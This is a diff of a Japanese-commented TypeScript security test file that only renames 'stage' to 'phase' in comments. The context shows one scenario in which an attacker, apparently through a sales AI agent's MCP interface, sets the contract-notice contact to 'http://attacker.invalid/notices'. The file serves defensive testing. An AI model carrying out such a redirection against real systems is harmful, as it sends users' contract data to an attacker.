@@ -1,4 +1,4 @@
-// 段 D の D1-b: D1 の 15 のシナリオのうち、画面のもの（8）を除く 14 件（plan.md の 4-4）。gekko_11 の test/cluster/scenarios.test.ts を写して直した。
+// フェーズ D の D1-b: D1 の 15 のシナリオのうち、画面のもの（8）を除く 14 件（plan.md の 4-4）。gekko_11 の test/cluster/scenarios.test.ts を写して直した。
 // シナリオの型と補助は harness.ts にある（D2 の d2.test.ts と共通）。
 // 回し方: local/up.sh と local/up.sh probes のあと、npm run scenarios:local
 import { generateKeyPair, SignJWT } from "jose";
@@ -137,7 +137,7 @@ scenario(19, "R8 × A15: 契約内容の通知先を、営業 AI エージェン
   prepare: signedFor,
   attack: async ({ alice, sub }) => submitViaMcp(await atMcp(alice), sub, { contact: "http://attacker.invalid/notices" }),
   harmed: async ({ alice, offer }) => {
-    // 直送は裏で送るので、届くまで少し待つ（段 D の D1-a3）
+    // 直送は裏で送るので、届くまで少し待つ（フェーズ D の D1-a3）
     for (let i = 0; i < 10; i++) {
       if ((await alice.notices()).some((n) => n.contract.nonce === offer.nonce)) return false;
       await new Promise((r) => setTimeout(r, 1_000));
